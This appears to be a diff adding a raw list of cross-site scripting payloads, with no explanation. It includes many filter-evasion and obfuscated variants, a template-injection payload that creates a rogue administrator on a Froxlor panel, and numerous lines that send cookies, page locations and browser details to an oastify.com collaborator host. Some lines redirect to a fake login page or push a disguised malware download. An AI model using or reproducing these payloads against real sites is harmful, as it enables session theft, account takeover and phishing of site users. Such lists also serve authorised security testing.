@@ -1,0 +1,103 @@
+<script>alert('XSS')</script>
+admin{{$emit.constructor`function+b(){var+metaTag%3ddocument.querySelector('meta[name%3d"csrf-token"]')%3bvar+csrfToken%3dmetaTag.getAttribute('content')%3bvar+xhr%3dnew+XMLHttpRequest()%3bvar+url%3d"https%3a//demo.froxlor.org/admin_admins.php"%3bvar+params%3d"new_loginname%3dabcd%26admin_password%3dAbcd%40%401234%26admin_password_suggestion%3dmgphdKecOu%26def_language%3den%26api_allowed%3d0%26api_allowed%3d1%26name%3dAbcd%26email%3dyldrmtest%40gmail.com%26custom_notes%3d%26custom_notes_show%3d0%26ipaddress%3d-1%26change_serversettings%3d0%26change_serversettings%3d1%26customers%3d0%26customers_ul%3d1%26customers_see_all%3d0%26customers_see_all%3d1%26domains%3d0%26domains_ul%3d1%26caneditphpsettings%3d0%26caneditphpsettings%3d1%26diskspace%3d0%26diskspace_ul%3d1%26traffic%3d0%26traffic_ul%3d1%26subdomains%3d0%26subdomains_ul%3d1%26emails%3d0%26emails_ul%3d1%26email_accounts%3d0%26email_accounts_ul%3d1%26email_forwarders%3d0%26email_forwarders_ul%3d1%26ftps%3d0%26ftps_ul%3d1%26mysqls%3d0%26mysqls_ul%3d1%26csrf_token%3d"%2bcsrfToken%2b"%26page%3dadmins%26action%3dadd%26send%3dsend"%3bxhr.open("POST",url,true)%3bxhr.setRequestHeader("Content-type","application/x-www-form-urlencoded")%3balert("Your+Froxlor+Application+has+been+completely+Hacked")%3bxhr.send(params)}%3ba%3db()`()}}
+i2lte%22%3e%3cscript%3ealert(1)%3c%2fscript%3eayawz
+<svg onload​='setTimeout(function() { alert("XSS"); }, 100);'>
+%22%27%3E%3CA%20HREF=%22http://%77%77%77%2E%67%6F%6F%67%6C%65%2E%63%6F%6D%22%3EXSS%3C/A%3E
+%3Cscript%3Ealert%28%27XSS%27%29%3C%2Fscript%3E
+&lt;script&gt;alert(&#39;XSS&#39;)&lt;/script&gt;
+<script>alert('XSS')</script>
+<ScRipT>alert('XSS')</sCrIpT>
+<img src="x" onerror="alert('XSS')">
+<input onfocus="alert('XSS')">
+<scr ipt>alert('XSS')</scr ipt>
+<script>setTimeout(function(){alert('XSS')}, 100);</script>
+<script>alert(String.fromCharCode(88,83,83));</script>
+var input = document.createElement('input');input.setAttribute('onfocus', 'alert("XSS")');document.body.appendChild(input);input.focus();
+<svg onload="alert('XSS')"></svg>
+<script>if(1<2){alert('XSS')}</script>
+<a href="javascript:alert('XSS')">Click me</a>
+<input type="hidden" value="<script>alert('XSS')</script>">
+<A HRef=//X55.is AutoFocus %26%2362 OnFocus%0C=import(href)>
+"prompt(document.domain)"
+<img/src=x onError="${x};alert(Hello);">
+<img%20hrEF="x"%20sRC="data:x,"%20oNLy=1%20oNErrOR=prompt`1`
+<img/src/onerror=setTimeout(atob(/YWxlcnQoMTMzNyk/.source))>
+%3cSvg%20Only%3d1%20OnLoad%3dconfirm(1)%3e
+<select><style></select><svg onload=alert(1)></style>
+"><img src=x onerrora=confirm() onerror=confirm(1)>
+<dETAILS%0aopen%0aonToGgle%0a%3d%0aa%3dprompt,a(origin)%20x>
+"><input%252bTyPE%25253d"hxlxmj"%252bSTyLe%25253d"display%25253anone%25253b"%252bonfocus%25253d"this.style.display%25253d'block'%25253b%252bthis.onfocus%25253dnull%25253b"%252boNMoUseOVer%25253d"this['onmo'%25252b'useover']%25253dnull%25253beval(String.fromCharCode(99,111,110,102,105,114,109,40,100,111,99,117,109,101,110,116,46,100,111,109,97,105,110,41))%25253b"%252bAuToFOcus>
+%3CSVG/oNlY=1%20ONlOAD=confirm(document.domain)%3E
+&#34;&gt;&lt;track/onerror=&#x27;confirm\%601\%60&#x27;&gt;
+"><track/onerror='confirm`1`'>
+<inpuT autofocus oNFocus="setTimeout(function() { /\/top['al'+'\u0065'+'rt']([!+[]+!+[]]+[![]+[]][+[]])/\/ }, 5000);"></inpuT%3E&lT;/stYle&lT;/titLe&lT;/teXtarEa&lT;/scRipt&gT;
+<inpuT autofocus oNFocus="setTimeout(function() { /*\*/top['al'+'\u0065'+'rt']([!+[]+!+[]]+[![]+[]][+[]])/*\*/ }, 5000);"></inpuT%3E&lT;/stYle&lT;/titLe&lT;/teXtarEa&lT;/scRipt&gT;
+<a href="javascript:alert('XSS');">Click me!</a>
+<script>eval('alert(1)');</script>
+<object data="javascript:alert(1);"></object>
+<a href="javascript:eval('alert(1)');">Click here</a>
+<input autofocus onfocus="alert('XSS')">
+<iframe srcdoc="<script>alert('XSS')</script>"></iframe>
+<style>@import url('javascript:alert(1)');</style>
+<meta http-equiv="refresh" content="0;url=javascript:alert(1)">
+<link rel="stylesheet" href="javascript:alert(1)">
+<script src="https://kj7xf2lpovuz5vedlnlv90yhb8h05qtf.oastify.com/malicious.js"></script>
+"><img src="x" onerror="alert(1)">
+<a href="http://example.com" onmouseover="alert('XSS')">Hover me!</a>
+<form action="javascript:alert('XSS')"></form>
+<input type="text" value="test" onfocus="alert('XSS')">
+<button onclick="alert('XSS')">Click me</button>
+<div onclick="alert('XSS')">Click here</div>
+"><iframe src="javascript:alert('XSS')"></iframe>
+<a href="javascript:confirm('XSS')">Click me</a>
+<img src="x" onError="confirm('XSS')">
+<select><option value="1" onfocus="alert(1)">Option</option></select>
+<audio autoplay><source src="javascript:alert('XSS')"></audio>
+#<script>alert(1)</script>
+#<img src=x onerror=alert(2)>
+#alert(3)
+#<script>alert(4)</script>
+#alert(5)
+#https://kj7xf2lpovuz5vedlnlv90yhb8h05qtf.oastify.com
+<script>window.location.href = "https://kj7xf2lpovuz5vedlnlv90yhb8h05qtf.oastify.com/fake-login?redirect=" + encodeURIComponent(document.URL);</script>
+<script>document.location = "https://kj7xf2lpovuz5vedlnlv90yhb8h05qtf.oastify.com/steal?cookie=" + document.cookie;</script>
+<a href="https://kj7xf2lpovuz5vedlnlv90yhb8h05qtf.oastify.com/malware.exe" download="Important_Update.exe">Click here to update</a>
+<script>window.location.href = "https://kj7xf2lpovuz5vedlnlv90yhb8h05qtf.oastify.com/malware.exe";</script>
+<img src="https://kj7xf2lpovuz5vedlnlv90yhb8h05qtf.oastify.com/?cookie=" + document.cookie>
+<img src="https://kj7xf2lpovuz5vedlnlv90yhb8h05qtf.oastify.com/admin-viewed?data="+document.cookie>
+<script> new Image().src="https://kj7xf2lpovuz5vedlnlv90yhb8h05qtf.oastify.com/?cookie="+document.cookie; </script>
+<script>fetch('https://kj7xf2lpovuz5vedlnlv90yhb8h05qtf.oastify.com/log?cookie='+document.cookie)</script>
+<a href="javascript:eval('new Image().src=\'https://kj7xf2lpovuz5vedlnlv90yhb8h05qtf.oastify.com/?cookie=\'+document.cookie')">Click me</a>
+<svg onload="fetch('https://kj7xf2lpovuz5vedlnlv90yhb8h05qtf.oastify.com/?cookie='+document.cookie)"></svg>
+<script><svg/onload='+/"/+/onmouseover=1/+(s=document.createElement(/script/.source), s.stack=Error().stack, s.src=(/,/+/kj7xf2lpovuz5vedlnlv90yhb8h05qtf.oastify.com/).slice(2), document.documentElement.appendChild(s))//'>
+<iframe srcdoc='<script>window.location="https://kj7xf2lpovuz5vedlnlv90yhb8h05qtf.oastify.com/iframe-srcdoc?"+btoa(parent.document.location)</script>'></iframe>
+<img src=x onerror=this.src='kj7xf2lpovuz5vedlnlv90yhb8h05qtf.oastify.com/?c='+document.cookie>
+<img src="x" onerror="this.src='http://kj7xf2lpovuz5vedlnlv90yhb8h05qtf.oastify.com/?c=' + encodeURIComponent(document.domain)">
+<img src="x" onerror="this.src='http://kj7xf2lpovuz5vedlnlv90yhb8h05qtf.oastify.com/?c=' + encodeURIComponent(document.cookie)">
+<img src="x" onerror="document.domain='example.com'; this.src='http://kj7xf2lpovuz5vedlnlv90yhb8h05qtf.oastify.com/?c=' + encodeURIComponent(document.domain)">
+<script>new Image().src = 'http://kj7xf2lpovuz5vedlnlv90yhb8h05qtf.oastify.com/log?cookie=' + document.cookie;</script>
+<script>fetch('http://kj7xf2lpovuz5vedlnlv90yhb8h05qtf.oastify.com/log?data=' + btoa(document.domain))</script>
+<script>fetch('http://kj7xf2lpovuz5vedlnlv90yhb8h05qtf.oastify.com/log?data=' + document.location)</script>
+<script>window.location='http://kj7xf2lpovuz5vedlnlv90yhb8h05qtf.oastify.com/log?location=' + document.location;</script>
+<script>fetch('http://kj7xf2lpovuz5vedlnlv90yhb8h05qtf.oastify.com/log?userAgent=' + navigator.userAgent)</script>
+<script>new Image().src = 'http://kj7xf2lpovuz5vedlnlv90yhb8h05qtf.oastify.com/log?referrer=' + document.referrer;</script>
+<script>fetch('http://kj7xf2lpovuz5vedlnlv90yhb8h05qtf.oastify.com/log?screen=' + window.screen.width + 'x' + window.screen.height)</script>
+<script>new Image().src = 'http://kj7xf2lpovuz5vedlnlv90yhb8h05qtf.oastify.com/log?history=' + btoa(window.history.length)</script>
+<script>new Image().src = 'http://kj7xf2lpovuz5vedlnlv90yhb8h05qtf.oastify.com/log?hostname=' + document.location.hostname;</script>
+<script>fetch('http://kj7xf2lpovuz5vedlnlv90yhb8h05qtf.oastify.com/log?title=' + encodeURIComponent(document.title))</script>
+<script>new Image().src = 'http://kj7xf2lpovuz5vedlnlv90yhb8h05qtf.oastify.com/log?lang=' + navigator.language;</script>
+<script>new Image().src = 'http://kj7xf2lpovuz5vedlnlv90yhb8h05qtf.oastify.com/log?cookieEnabled=' + navigator.cookieEnabled;</script>
+<script>fetch('http://kj7xf2lpovuz5vedlnlv90yhb8h05qtf.oastify.com/log?time=' + new Date().getTime())</script>
+<script>fetch('http://kj7xf2lpovuz5vedlnlv90yhb8h05qtf.oastify.com/log?page=' + encodeURIComponent(document.location.href))</script>
+<script>new Image().src = 'http://kj7xf2lpovuz5vedlnlv90yhb8h05qtf.oastify.com/log?screenColorDepth=' + window.screen.colorDepth;</script>
+<script>new Image().src = 'http://kj7xf2lpovuz5vedlnlv90yhb8h05qtf.oastify.com/log?platform=' + navigator.platform;</script>
+<script>new Image().src = 'http://kj7xf2lpovuz5vedlnlv90yhb8h05qtf.oastify.com/log?timezone=' + Intl.DateTimeFormat().resolvedOptions().timeZone;</script>
+<script>new Image().src = 'http://kj7xf2lpovuz5vedlnlv90yhb8h05qtf.oastify.com/log?ip=' + btoa(window.location.hostname);</script>
+<script>new Image().src = 'http://kj7xf2lpovuz5vedlnlv90yhb8h05qtf.oastify.com/log?agent=' + encodeURIComponent(navigator.userAgent);</script>
+<script>document.write('<img src="http://kj7xf2lpovuz5vedlnlv90yhb8h05qtf.oastify.com?cookie='+document.cookie+'">');</script>
+<img src="https://kj7xf2lpovuz5vedlnlv90yhb8h05qtf.oastify.com/cookie?value='+document.cookie+'">
+<iframe src="https://kj7xf2lpovuz5vedlnlv90yhb8h05qtf.oastify.com/?cookie='+document.cookie+'"></iframe>
+<img src="https://kj7xf2lpovuz5vedlnlv90yhb8h05qtf.oastify.com/cookie?cookie='+document.cookie+'" onerror="alert('XSS')">
+<img src="https://kj7xf2lpovuz5vedlnlv90yhb8h05qtf.oastify.com/cookie?value='+document.cookie+'" onerror="alert('XSS')">
+<object data="https://kj7xf2lpovuz5vedlnlv90yhb8h05qtf.oastify.com/xss?cookie=' + document.cookie">
+<script>fetch('https://kj7xf2lpovuz5vedlnlv90yhb8h05qtf.oastify.com/log?cookie='+document.cookie);</script>
